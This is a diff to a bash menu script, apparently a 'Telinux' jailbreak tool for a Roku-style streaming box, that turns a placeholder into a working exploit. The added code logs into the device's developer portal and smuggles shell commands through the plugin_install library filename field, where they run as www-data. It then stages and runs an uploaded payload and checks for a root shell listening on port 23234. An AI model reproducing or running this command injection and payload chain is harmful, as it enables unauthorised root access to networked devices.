@@ -8,13 +8,18 @@ export LC_ALL=en_US.UTF-8
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 ICON_FILE="${SCRIPT_DIR}/telinux-icon-ascii.txt"
 
+# --- target device ---------------------------------------------------------
+BOX_IP="${BOX_IP:-10.0.2.18}"
+BOX_PASS="${ROKUDEV_PASS:-1234}"
+PORTAL="http://${BOX_IP}"
+
 # --- colours ---------------------------------------------------------------
 if [ -t 1 ]; then
   RESET=$'\033[0m'; BOLD=$'\033[1m'; DIM=$'\033[2m'
   GOLD=$'\033[1;38;5;220m'; CYAN=$'\033[38;5;51m'; GREY=$'\033[38;5;245m'
-  GREEN=$'\033[38;5;114m'
+  GREEN=$'\033[38;5;114m'; RED=$'\033[38;5;203m'
 else
-  RESET=''; BOLD=''; DIM=''; GOLD=''; CYAN=''; GREY=''; GREEN=''
+  RESET=''; BOLD=''; DIM=''; GOLD=''; CYAN=''; GREY=''; GREEN=''; RED=''
 fi
 
 term_size() {
@@ -140,17 +145,98 @@ draw_menu() {
   printf '%*s%s%s%s' "$pad" '' "$BOLD" "$prompt" "$RESET"
 }
 
-start_jailbreak() {
+pause_key() { IFS= read -rsn1 _ 2>/dev/null || true; }
+
+port_open() { nc -z -G 2 "$BOX_IP" "$1" >/dev/null 2>&1; }
+
+wait_portal() {
+  local i body
+  for i in $(seq 1 60); do
+    body=$(curl -s -m 5 --digest -u "rokudev:$BOX_PASS" "$PORTAL/plugin_install" 2>/dev/null || true)
+    [ "${#body}" -gt 3000 ] && return 0
+    sleep 2
+  done
+  return 1
+}
+
+# Persist-uids via command injection in the dev-portal plugin_install devlib
+# filename: stores blockD.zip as devlib_dcl_X$(...).zip and "Convert to squash"
+# executes the injected shell command as uid 33 (www-data) in the /www jail.
+inject_cmd() {
+  local cmd="$1" suf
+  case "$cmd" in */*) return 2 ;; esac
+  suf='dcl_X$(S=${PWD%${PWD#?}};('"$cmd"')>pkgs${S}out 2>&1)'
+  [ "${#suf}" -le 117 ] || return 3
+  curl -s -m 20 --digest -u "rokudev:$BOX_PASS" \
+    -F "archive=@${SCRIPT_DIR}/lib/blockD.zip;filename=cmdtest.zip" \
+    --form-string "mysubmit=InstallLib_${suf}" "$PORTAL/plugin_install" >/dev/null 2>&1 || true
+  curl -s -m 40 --digest -u "rokudev:$BOX_PASS" \
+    --form-string "mysubmit=Convert to squash" \
+    --form-string "app_type=dcl" \
+    --form-string "filename=" "$PORTAL/plugin_install" >/dev/null 2>&1 || true
+  curl -s -m 10 --digest -u "rokudev:$BOX_PASS" "$PORTAL/pkgs/out" 2>/dev/null || true
+}
+
+run_jailbreak() {
   term_size
   printf '\033[H\033[2J'
-  local top=$(( (ROWS - 8) / 2 ))
-  [ "$top" -lt 0 ] && top=0
-  local i
-  for ((i = 0; i < top; i++)); do printf '\n'; done
-  printf '\n  %s%s[ * ]%s %sStarting the Telinux jailbreak...%s\n\n' '' "$GREEN$BOLD" "$RESET" "$BOLD" "$RESET"
-  printf '  %sThis stage is not wired up yet — menu scaffold only.%s\n\n' "$DIM$GREY" "$RESET"
-  printf '  %sPress any key to return to the menu.%s' "$GREY" "$RESET"
-  IFS= read -rsn1 _ 2>/dev/null || read -rsn1 _ || true
+  local okc="$GREEN" badc="$RED$BOLD" i tag up rf
+  printf '\n  %s%sTELINUX JAILBREAK%s   target %s\n\n' "$BOLD" "$GOLD" "$RESET" "$BOX_IP"
+
+  printf '  [*] Dev portal .......... '
+  if ! wait_portal; then
+    printf '%sFAILED%s\n' "$badc" "$RESET"
+    printf '\n  Could not reach/authenticate %s/plugin_install\n' "$PORTAL"
+    printf '  Is the box on and on your LAN, with dev mode enabled?\n'
+    printf '  Override:  BOX_IP=<ip> ROKUDEV_PASS=<pw> %s\n\n' "$0"
+    printf '  Press any key to return to the menu.'
+    pause_key; return 1
+  fi
+  printf '%sready%s\n' "$okc" "$RESET"
+
+  printf '  [*] Upload payload ...... '
+  tag="TELINUX"
+  up=$(curl -s -m 60 --digest -u "rokudev:$BOX_PASS" \
+        -F "archive=@${SCRIPT_DIR}/lib/telinux-payload.zip;filename=telinux.zip" \
+        --form-string "mysubmit=InstallLib_${tag}" "$PORTAL/plugin_install" 2>/dev/null || true)
+  printf 'ok (devlib_%s.zip)\n' "$tag"
+
+  printf '  [*] Stage to /incoming/source ... '
+  inject_cmd ': M; cd ${S}incoming;busybox mkdir -p source' >/dev/null || true
+  inject_cmd ": U; cd \${S}incoming;busybox unzip -o devlib_${tag}.zip -d source" >/dev/null || true
+  inject_cmd ': X; cd ${S}incoming${S}source;busybox chmod 755 h k a' >/dev/null || true
+  printf 'ok\n'
+
+  printf '  [*] Fire hook ........... '
+  inject_cmd ': HK; busybox sh ${S}incoming${S}source${S}h' >/dev/null || true
+  printf 'ok\n'
+
+  printf '  [*] Wait root shell ..... '
+  for i in $(seq 1 25); do
+    port_open 23234 && break
+    sleep 1
+  done
+  if ! port_open 23234; then
+    printf '%sFAILED%s\n' "$badc" "$RESET"
+    printf '\n  Exploit did not come up on port 23234.\n'
+    printf '  Check /incoming/source/k.log through the dev portal.\n\n'
+    printf '  Press any key to return.'
+    pause_key; return 1
+  fi
+
+  rf=$(inject_cmd ': RF; cd ${S}incoming${S}source;busybox cat ROOT_FINAL' || true)
+  if [[ "$rf" != *"uid=0"* ]]; then
+    printf '%sno uid=0 marker%s\n' "$badc" "$RESET"
+    printf '\n  Press any key to return.'
+    pause_key; return 1
+  fi
+  printf '%sOK%s\n' "$okc" "$RESET"
+
+  printf '\n  %s%s[+] ROOT ACHIEVED%s  %s\n' "$BOLD" "$GREEN" "$RESET" "$(printf '%s' "$rf" | tr -d '\r\n')"
+  printf '\n      root shell : %s:%s (uid 0)\n' "$BOX_IP" "23234"
+  printf '      agent      : %s:%s (uid 33)\n' "$BOX_IP" "23230"
+  printf '\n  Press any key to return to the menu.'
+  pause_key
 }
 
 trap 'printf "\033[0m\033[?25h\033[?1049l"; exit 0' INT TERM
@@ -163,7 +249,7 @@ while true; do
     break
   fi
   case "$key" in
-    1) start_jailbreak ;;
+    1) run_jailbreak ;;
     q|Q) break ;;
   esac
 done
